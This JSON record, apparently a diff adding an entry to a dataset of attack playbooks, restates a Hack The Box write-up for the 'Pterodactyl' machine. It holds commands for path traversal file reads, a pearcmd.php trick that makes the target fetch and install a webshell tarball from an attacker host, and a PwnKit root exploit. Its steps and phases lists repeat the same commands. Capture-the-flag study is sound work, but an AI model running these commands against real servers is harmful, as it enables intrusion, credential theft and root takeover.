@@ -1,0 +1,284 @@
+{
+  "id": "momenbasel-htb-writeups-pterodactyl-8f59fc9",
+  "technique_id": "TECH-530CDCAF6DCA2A01",
+  "name": "Pterodactyl",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Hack The Box",
+  "difficulty": "insane",
+  "os": "Linux",
+  "services": [
+    "http",
+    "https",
+    "ssh",
+    "smtp",
+    "mysql"
+  ],
+  "technologies": [
+    "PHP",
+    "MySQL",
+    "Python",
+    "nginx",
+    "Git"
+  ],
+  "description": "Pterodactyl targets the Pterodactyl game-server management panel running on openSUSE. The chain is: 1. Directory traversal in the Pterodactyl panel (CVE-2025-49132) for arbitrary file read / panel takeover 2. PEAR pearcmd.php LFI-to-RCE technique - register-argc-argv allowed in php.ini -> pearcmd.php argument-injection produces a webshell 3. PAM / Polkit privilege escalation chain for root openSUSE's path conventions and PAM stack differ from Debian/Ubuntu, complicating off-the-shelf techniques.",
+  "concept": "Pterodactyl targets the Pterodactyl game-server management panel running on openSUSE. The chain is: 1. Directory traversal in the Pterodactyl panel (CVE-2025-49132) for arbitrary file read / panel takeover 2. PEAR pearcmd.php LFI-to-RCE technique - register-argc-argv allowed in php.ini -> pearcmd.php argument-injection produces a webshell 3. PAM / Polkit privilege escalation chain for root openSUSE's path conventions and PAM stack differ from Debian/Ubuntu, complicating off-the-shelf techniques.",
+  "objective": "Reproduce the documented solution for Pterodactyl and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "CVE-2025-49132 - Pterodactyl panel path traversal in file management endpoint",
+    "PEAR pearcmd.php LFI -> RCE (requires register_argc_argv = On and PEAR installed)",
+    "php.ini register_argc_argv enables argv to be read from URL query string",
+    "pearcmd.php install --installroot=/path/to/webroot package.tgz writes attacker-controlled package.tgz content into webroot",
+    "PAM stack abuse on openSUSE (/etc/pam.d/)",
+    "Polkit/pkexec known CVEs (CVE-2021-4034 PwnKit, CVE-2025-XXX per Pterodactyl patch state)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "register_argc_argv = On + reachable pearcmd.php = guaranteed RCE primitive. This is a 2018-era trick still landing on 2026 Insane boxes.",
+    "Pterodactyl is widely deployed for game-server hosting; its file-management endpoints are a high-value target.",
+    "openSUSE breaks assumptions: Polkit, PAM, default paths all differ from Debian/Ubuntu. Always read /etc/os-release first.",
+    "PwnKit (CVE-2021-4034) remains one of the most reliable Linux LPEs in 2026 due to slow patching cadence on niche distros."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "momenbasel/htb-writeups",
+    "url": "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Pterodactyl/README.md",
+    "author": "momenbasel",
+    "license": "MIT",
+    "path": "machines/insane/Pterodactyl/README.md",
+    "commit": "a3a1efa73e3a935bc423941ac622fde48475b6c6",
+    "retrieved_at": "2026-11-23T21:43:43.463477+00:00",
+    "content_sha256": "956e7745e892ab760027444bf3e8f9019e56ab81e57d3cfc65ef158d3d709ae2",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "external_writeups": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Pterodactyl/README.md"
+    ],
+    "playbook_sha256": "d14931b45fc5f4d6bfc786ae4a2696203d7e47dae343631f322758b7f1eca56f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 5,
+      "passed": 5,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Pterodactyl/README.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/insane/Pterodactyl/README.md"
+  ],
+  "source_repository": "momenbasel/htb-writeups",
+  "author": "momenbasel",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:43.463538+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Pterodactyl",
+      "general",
+      "Hack The Box"
+    ],
+    "services": [
+      "http",
+      "https",
+      "ssh",
+      "smtp",
+      "mysql"
+    ],
+    "os": "Linux"
+  },
+  "steps": [
+    {
+      "id": "1-recon",
+      "phase": "recon",
+      "title": "1. Recon",
+      "action": "Identify Pterodactyl version on /api/application or page metadata.",
+      "purpose": "",
+      "precondition": "",
+      "command": "nmap -p- --min-rate=10000 -sV -sC pterodactyl.htb\n# 22  ssh\n# 443 https -> Pterodactyl Panel",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. CVE-2025-49132 - Panel Path Traversal",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-cve-2025-49132-panel-path-traversal",
+      "phase": "analysis",
+      "title": "2. CVE-2025-49132 - Panel Path Traversal",
+      "action": "Use traversal to read panel .env and recover APP_KEY, DB creds, and mail SMTP credentials.",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -sk \"https://pterodactyl.htb/api/client/servers//files/contents?file=../../../../../../etc/passwd\" \\\n  -H \"Authorization: Bearer \"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. PEAR pearcmd.php LFI-to-RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-pear-pearcmd-php-lfi-to-rce",
+      "phase": "exploitation",
+      "title": "3. PEAR pearcmd.php LFI-to-RCE",
+      "action": "register_argc_argv = On in php.ini means PHP populates $argv from the query string. When pearcmd.php is reachable via LFI, parameters become CLI args: Browse to written webshell -> RCE as nginx/pterodactyl user.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Upload a malicious .tgz via attacker HTTP server containing a PHP webshell\npython3 -m http.server 80\n\n# Trigger LFI -> pearcmd.php with install command\ncurl -sk \"https://pterodactyl.htb/?+config-create+/&file=/usr/share/pear/pearcmd.php&+install+-R+/var/www/html+http://{target_ip}/pwn.tgz\"\n\n# Or argv-injection variant:\ncurl -sk \"https://pterodactyl.htb/index.php?+install+-R+/var/www/html+http://{target_ip}/pwn.tgz&file=/usr/share/pear/pearcmd.php\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. Root via PAM / Polkit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-root-via-pam-polkit",
+      "phase": "analysis",
+      "title": "5. Root via PAM / Polkit",
+      "action": "Enumerate openSUSE specifics: PwnKit: If PwnKit is patched, look for polkit rules (/etc/polkit-1/rules.d/) granting wheel-group org.freedesktop.systemd1.manage-units or similar, then start a malicious systemd user-service.",
+      "purpose": "",
+      "precondition": "",
+      "command": "ls -la /etc/pam.d/\ncat /etc/pam.d/common-auth-pc\n# Look for misconfigured \"auth sufficient pam_listfile.so\" or world-writable conf\npkexec --version\n# 0.120 -> PwnKit CVE-2021-4034 if unpatched",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-root-via-pam-polkit-command-2",
+      "phase": "analysis",
+      "title": "5. Root via PAM / Polkit (command 2)",
+      "action": "Enumerate openSUSE specifics: PwnKit: If PwnKit is patched, look for polkit rules (/etc/polkit-1/rules.d/) granting wheel-group org.freedesktop.systemd1.manage-units or similar, then start a malicious systemd user-service.",
+      "purpose": "",
+      "precondition": "",
+      "command": "git clone https://github.com/berdav/CVE-2021-4034 && cd CVE-2021-4034\nmake && ./cve-2021-4034\n# euid=0",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-recon",
+      "phase": "recon",
+      "title": "1. Recon",
+      "action": "Identify Pterodactyl version on /api/application or page metadata.",
+      "purpose": "",
+      "precondition": "",
+      "command": "nmap -p- --min-rate=10000 -sV -sC pterodactyl.htb\n# 22  ssh\n# 443 https -> Pterodactyl Panel",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. CVE-2025-49132 - Panel Path Traversal",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-cve-2025-49132-panel-path-traversal",
+      "phase": "analysis",
+      "title": "2. CVE-2025-49132 - Panel Path Traversal",
+      "action": "Use traversal to read panel .env and recover APP_KEY, DB creds, and mail SMTP credentials.",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -sk \"https://pterodactyl.htb/api/client/servers//files/contents?file=../../../../../../etc/passwd\" \\\n  -H \"Authorization: Bearer \"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. PEAR pearcmd.php LFI-to-RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-pear-pearcmd-php-lfi-to-rce",
+      "phase": "exploitation",
+      "title": "3. PEAR pearcmd.php LFI-to-RCE",
+      "action": "register_argc_argv = On in php.ini means PHP populates $argv from the query string. When pearcmd.php is reachable via LFI, parameters become CLI args: Browse to written webshell -> RCE as nginx/pterodactyl user.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Upload a malicious .tgz via attacker HTTP server containing a PHP webshell\npython3 -m http.server 80\n\n# Trigger LFI -> pearcmd.php with install command\ncurl -sk \"https://pterodactyl.htb/?+config-create+/&file=/usr/share/pear/pearcmd.php&+install+-R+/var/www/html+http://{target_ip}/pwn.tgz\"\n\n# Or argv-injection variant:\ncurl -sk \"https://pterodactyl.htb/index.php?+install+-R+/var/www/html+http://{target_ip}/pwn.tgz&file=/usr/share/pear/pearcmd.php\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. Root via PAM / Polkit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-root-via-pam-polkit",
+      "phase": "analysis",
+      "title": "5. Root via PAM / Polkit",
+      "action": "Enumerate openSUSE specifics: PwnKit: If PwnKit is patched, look for polkit rules (/etc/polkit-1/rules.d/) granting wheel-group org.freedesktop.systemd1.manage-units or similar, then start a malicious systemd user-service.",
+      "purpose": "",
+      "precondition": "",
+      "command": "ls -la /etc/pam.d/\ncat /etc/pam.d/common-auth-pc\n# Look for misconfigured \"auth sufficient pam_listfile.so\" or world-writable conf\npkexec --version\n# 0.120 -> PwnKit CVE-2021-4034 if unpatched",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-root-via-pam-polkit-command-2",
+      "phase": "analysis",
+      "title": "5. Root via PAM / Polkit (command 2)",
+      "action": "Enumerate openSUSE specifics: PwnKit: If PwnKit is patched, look for polkit rules (/etc/polkit-1/rules.d/) granting wheel-group org.freedesktop.systemd1.manage-units or similar, then start a malicious systemd user-service.",
+      "purpose": "",
+      "precondition": "",
+      "command": "git clone https://github.com/berdav/CVE-2021-4034 && cd CVE-2021-4034\nmake && ./cve-2021-4034\n# euid=0",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "nmap",
+    "curl",
+    "python",
+    "file",
+    "git"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:43.466086+00:00",
+  "updated_at": "2026-11-26T16:35:34.342934+00:00"
+}
